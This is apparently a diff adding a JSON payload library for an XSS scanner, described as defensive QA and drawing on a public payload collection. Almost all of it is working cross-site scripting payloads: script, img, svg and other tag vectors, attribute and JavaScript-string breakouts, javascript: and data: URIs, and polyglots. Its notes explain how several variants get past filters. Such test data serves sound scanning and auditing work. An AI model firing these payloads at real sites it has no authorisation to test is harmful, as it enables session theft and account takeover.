@@ -1,0 +1,312 @@
+{
+  "metadata": {
+    "name": "Ragnarok XSS Payload Library",
+    "author": "BeardedVikingTX | Bearded Viking",
+    "company": "Valhalla Security Labs",
+    "version": "1.0.0",
+    "category": "Cross-Site Scripting Detection & Verification",
+    "classification": "Defensive QA & Regression Audit",
+    "execution_mode": "controlled_staging_and_offline_audit",
+    "schema_version": "1.0",
+    "source": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/XSS%20Injection",
+    "description": "Tiered XSS payload library. Tier 0 sends a pure alphanumeric canary to detect reflection cheaply. Tier 1 sends context-specific exploit payloads ONLY on reflective parameters. Every payload embeds a unique nonce ({{NONCE}}) so stage 10 can unambiguously anchor reflection detection.",
+    "changelog": [
+      {"version": "1.0.0", "note": "Initial library — tiered canary + HTML/attr/JS/URL contexts + polyglots"}
+    ]
+  },
+  "safety": {
+    "network_requests": true,
+    "database_modifications": false,
+    "external_callbacks": false,
+    "authentication_attempts": false,
+    "security_control_evasion": false,
+    "oast_callbacks": false
+  },
+  "verification_rules": {
+    "confidence_levels": {
+      "high": "Payload reflected verbatim (full trigger chars intact) with nonce present in response",
+      "medium": "Nonce reflected but payload partially modified or truncated",
+      "low": "Nonce reflected but key chars are HTML/URL/CSS-encoded",
+      "none": "No reflection detected"
+    },
+    "severity_mapping": {
+      "critical": "Stored XSS or XSS in authenticated/admin context",
+      "high": "Reflected XSS confirmed in an unauthenticated context",
+      "medium": "Partial reflection or context requires manual verification",
+      "low": "Weak signal worth manual review"
+    },
+    "crt_categories": {
+      "xss_reflected": "Cross-Site Scripting (XSS) — Reflected",
+      "xss_stored": "Cross-Site Scripting (XSS) — Stored",
+      "xss_dom": "Cross-Site Scripting (XSS) — DOM-Based"
+    }
+  },
+  "test_cases": [
+
+    {
+      "id": "RGN-XSS-CANARY-001",
+      "name": "Tier-0 Canary — Reflection Detection",
+      "tier": 0,
+      "context": "any",
+      "enabled": true,
+      "category": "reflection_detection",
+      "classification": {"family": "XSS", "cwe": "CWE-79", "crt_category": "xss_reflected"},
+      "description": "Pure alphanumeric canary. If this reflects, the parameter is at least minimally reflective — proceed to tier 1 with context-specific payloads. If it doesn't reflect, skip tier 1 entirely (saves 90%+ of requests on non-reflective parameters).",
+      "input": [
+        "VSLXSS{{NONCE}}"
+      ],
+      "verification": {
+        "suggested_severity": "low",
+        "false_positive_patterns": []
+      },
+      "notes": "Canary is pure alphanumeric so no encoding can touch it. If it doesn't appear in the response, no XSS is possible on this parameter."
+    },
+
+    {
+      "id": "RGN-XSS-HTML-SCRIPT-001",
+      "name": "HTML Context — Script Tag",
+      "tier": 1,
+      "context": "html_text",
+      "enabled": true,
+      "category": "html_context",
+      "classification": {"family": "XSS", "cwe": "CWE-79", "crt_category": "xss_reflected"},
+      "description": "Script tag payloads for HTML text context. Executes if the response contains the payload verbatim.",
+      "input": [
+        "<script>alert('{{NONCE}}')</script>",
+        "<script>confirm('{{NONCE}}')</script>",
+        "<script>prompt('{{NONCE}}')</script>",
+        "<script>alert(document.domain+'{{NONCE}}')</script>",
+        "<script>alert(window.origin+'{{NONCE}}')</script>",
+        "<script>alert(document.cookie+'{{NONCE}}')</script>"
+      ],
+      "verification": {
+        "suggested_severity": "high",
+        "false_positive_patterns": []
+      },
+      "notes": "Script tag payloads for HTML text context. Executes if the response contains the payload verbatim."
+    },
+
+    {
+      "id": "RGN-XSS-HTML-IMG-001",
+      "name": "HTML Context — Img Onerror",
+      "tier": 1,
+      "context": "html_text",
+      "enabled": true,
+      "category": "html_context",
+      "classification": {"family": "XSS", "cwe": "CWE-79", "crt_category": "xss_reflected"},
+      "description": "Image tag with onerror handler. Fires even when <script> is filtered — broader coverage than script tag.",
+      "input": [
+        "<img src=x onerror=alert('{{NONCE}}')>",
+        "<img src=1 onerror=alert('{{NONCE}}')>",
+        "<img src=//x{{NONCE}} onerror=alert('{{NONCE}}')>",
+        "<img/src=x onerror=alert('{{NONCE}}')>",
+        "<img src=x onerror=confirm('{{NONCE}}')>"
+      ],
+      "verification": {
+        "suggested_severity": "high",
+        "false_positive_patterns": []
+      },
+      "notes": "Img onerror bypasses many <script>-only filters. The slash-instead-of-space variant ('/src=') bypasses space-stripping."
+    },
+
+    {
+      "id": "RGN-XSS-HTML-SVG-001",
+      "name": "HTML Context — SVG Onload",
+      "tier": 1,
+      "context": "html_text",
+      "enabled": true,
+      "category": "html_context",
+      "classification": {"family": "XSS", "cwe": "CWE-79", "crt_category": "xss_reflected"},
+      "description": "SVG onload handler. Often passes through filters that strip script/img tags.",
+      "input": [
+        "<svg onload=alert('{{NONCE}}')>",
+        "<svg/onload=alert('{{NONCE}}')>",
+        "<svg onload=confirm('{{NONCE}}')>",
+        "<svg><script>alert('{{NONCE}}')</script></svg>",
+        "<svg><animate onbegin=alert('{{NONCE}}') attributeName=x dur=1s>"
+      ],
+      "verification": {
+        "suggested_severity": "high",
+        "false_positive_patterns": []
+      },
+      "notes": "SVG events are widely supported and often missed by blacklist filters."
+    },
+
+    {
+      "id": "RGN-XSS-HTML-OTHER-001",
+      "name": "HTML Context — Other Tag Vectors",
+      "tier": 1,
+      "context": "html_text",
+      "enabled": true,
+      "category": "html_context",
+      "classification": {"family": "XSS", "cwe": "CWE-79", "crt_category": "xss_reflected"},
+      "description": "Less-common HTML5 tag vectors — body, details, video, audio, marquee, iframe.",
+      "input": [
+        "<body onload=alert('{{NONCE}}')>",
+        "<details open ontoggle=alert('{{NONCE}}')>",
+        "<video><source onerror=alert('{{NONCE}}')>",
+        "<audio src=x onerror=alert('{{NONCE}}')>",
+        "<marquee onstart=alert('{{NONCE}}')>",
+        "<iframe src=javascript:alert('{{NONCE}}')>",
+        "<iframe srcdoc=\"<script>alert('{{NONCE}}')</script>\">"
+      ],
+      "verification": {
+        "suggested_severity": "high",
+        "false_positive_patterns": []
+      },
+      "notes": "Different tags fire on different WAF configurations. Worth sending all of them if tier-0 canary reflected."
+    },
+
+    {
+      "id": "RGN-XSS-ATTR-DQ-001",
+      "name": "Attribute Context — Double-Quote Breakout",
+      "tier": 1,
+      "context": "attribute",
+      "enabled": true,
+      "category": "attribute_context",
+      "classification": {"family": "XSS", "cwe": "CWE-79", "crt_category": "xss_reflected"},
+      "description": "Break out of a double-quoted attribute value using a quote, then inject an event handler.",
+      "input": [
+        "\" onmouseover=\"alert('{{NONCE}}')",
+        "\" onfocus=\"alert('{{NONCE}}')",
+        "\" onblur=\"alert('{{NONCE}}')",
+        "\" onload=\"alert('{{NONCE}}')",
+        "\" onclick=\"alert('{{NONCE}}')",
+        "\" autofocus onfocus=\"alert('{{NONCE}}')\" x=\""
+      ],
+      "verification": {
+        "suggested_severity": "high",
+        "false_positive_patterns": []
+      },
+      "notes": "Sent when the tier-0 canary reflected but the surrounding context looks like an attribute (e.g. <input value=\"CANARY\">)."
+    },
+
+    {
+      "id": "RGN-XSS-ATTR-SQ-001",
+      "name": "Attribute Context — Single-Quote Breakout",
+      "tier": 1,
+      "context": "attribute",
+      "enabled": true,
+      "category": "attribute_context",
+      "classification": {"family": "XSS", "cwe": "CWE-79", "crt_category": "xss_reflected"},
+      "description": "Break out of a single-quoted attribute value using a single quote, then inject an event handler.",
+      "input": [
+        "' onmouseover='alert('{{NONCE}}')",
+        "' onfocus='alert('{{NONCE}}')",
+        "' onblur='alert('{{NONCE}}')",
+        "' onload='alert('{{NONCE}}')",
+        "' onclick='alert('{{NONCE}}')",
+        "' autofocus onfocus='alert('{{NONCE}}')' x='"
+      ],
+      "verification": {
+        "suggested_severity": "high",
+        "false_positive_patterns": []
+      },
+      "notes": "Single-quote breakout. Often missed if app uses addslashes-style escaping inconsistently."
+    },
+
+    {
+      "id": "RGN-XSS-JS-001",
+      "name": "JS Context — String Breakout",
+      "tier": 1,
+      "context": "js_string",
+      "enabled": true,
+      "category": "js_context",
+      "classification": {"family": "XSS", "cwe": "CWE-79", "crt_category": "xss_reflected"},
+      "description": "Break out of a JavaScript string literal, then inject code. Used when the parameter lands inside <script>var x = 'USER_INPUT'</script>.",
+      "input": [
+        "';alert('{{NONCE}}');//",
+        "\";alert('{{NONCE}}');//",
+        "\\';alert('{{NONCE}}');//",
+        "';confirm('{{NONCE}}');//",
+        "';alert(document.domain+'{{NONCE}}');//",
+        "</script><script>alert('{{NONCE}}')</script>"
+      ],
+      "verification": {
+        "suggested_severity": "high",
+        "false_positive_patterns": []
+      },
+      "notes": "The </script> closeout is the nuclear option — works even if quotes are escaped, since the HTML parser sees the tag boundary."
+    },
+
+    {
+      "id": "RGN-XSS-URL-JS-001",
+      "name": "URL Context — javascript: Scheme",
+      "tier": 1,
+      "context": "url",
+      "enabled": true,
+      "category": "url_context",
+      "classification": {"family": "XSS", "cwe": "CWE-79", "crt_category": "xss_reflected"},
+      "description": "Inject a javascript: URI into a URL context (href, src, action). Fires when the link is clicked or auto-loaded.",
+      "input": [
+        "javascript:alert('{{NONCE}}')",
+        "javascript:alert('{{NONCE}}')//",
+        "javascript:confirm('{{NONCE}}')",
+        "JaVaScRiPt:alert('{{NONCE}}')",
+        "java\tscript:alert('{{NONCE}}')",
+        "&#106;avascript:alert('{{NONCE}}')"
+      ],
+      "verification": {
+        "suggested_severity": "high",
+        "false_positive_patterns": []
+      },
+      "notes": "javascript: URIs fire on click or auto-load depending on context. Case + tab variants bypass naive scheme filters."
+    },
+
+    {
+      "id": "RGN-XSS-URL-DATA-001",
+      "name": "URL Context — data: URI",
+      "tier": 1,
+      "context": "url",
+      "enabled": true,
+      "category": "url_context",
+      "classification": {"family": "XSS", "cwe": "CWE-79", "crt_category": "xss_reflected"},
+      "description": "data: URI payload. Often allowed by filters that block javascript:.",
+      "input": [
+        "data:text/html,<script>alert('{{NONCE}}')</script>",
+        "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",
+        "data:text/html,<script>alert('{{NONCE}}')</script>"
+      ],
+      "verification": {
+        "suggested_severity": "high",
+        "false_positive_patterns": []
+      },
+      "notes": "data: URIs work in href, src, and iframe src. Frequently less-filtered than javascript:."
+    },
+
+    {
+      "id": "RGN-XSS-POLYGLOT-001",
+      "name": "Context Polyglot",
+      "tier": 1,
+      "context": "any",
+      "enabled": true,
+      "category": "polyglot",
+      "classification": {"family": "XSS", "cwe": "CWE-79", "crt_category": "xss_reflected"},
+      "description": "Polyglot payloads that fire in multiple contexts — HTML text, attributes, JS strings, URLs. Designed to work regardless of where the app placed the input.",
+      "input": [
+        "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */oNcliCk=alert('{{NONCE}}') )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\x3csVg/<sVg/oNloAd=alert('{{NONCE}}')//>\\x3e",
+        "'\"><img src=x onerror=alert('{{NONCE}}')>",
+        "\"><svg/onload=alert('{{NONCE}}')>",
+        "'\"><script>alert('{{NONCE}}')</script>"
+      ],
+      "verification": {
+        "suggested_severity": "high",
+        "false_positive_patterns": []
+      },
+      "notes": "Polyglots fire in multiple contexts. Useful when we can't tell where the payload landed, or when we only have budget for a few payloads."
+    }
+
+  ],
+  "global_assertions": {
+    "no_database_error_disclosure": true,
+    "no_stack_trace_disclosure": true,
+    "no_unhandled_exception": true,
+    "no_unexpected_state_change": true,
+    "no_sensitive_data_in_logs": true
+  },
+  "destructive_payload_filter": {
+    "note": "XSS payloads don't modify server state. Filter kept for symmetry with other stages but no current patterns.",
+    "patterns": [],
+    "override_required": false
+  }
+}
